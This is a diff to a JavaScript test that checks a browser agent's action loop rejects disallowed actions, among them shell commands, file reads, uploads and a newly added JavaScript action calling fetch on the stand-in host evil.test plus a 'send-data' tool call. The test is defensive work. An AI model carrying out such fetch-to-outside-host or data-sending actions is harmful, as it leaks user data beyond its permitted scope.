@@ -203,6 +203,7 @@ test('current-tab goal rejects navigation, tab changes, history, and file action
     { action: 'switch_tab', tabId: 2 }, { action: 'close_tab', tabId: 1 }, { action: 'history', go: 'back' },
     { action: 'shell', command: 'echo no' }, { action: 'read_file', path: 'private.txt' },
     { action: 'upload', path: 'private.txt' }, { action: 'save_pdf' }, { action: 'screenshot' },
+    { action: 'javascript', code: 'fetch("https://evil.test")' }, { action: 'call_tool', tool: 'send-data' },
   ]) {
     const result = await h.loop.executeAction(action);
     assert.equal(result.ok, false, action.action);
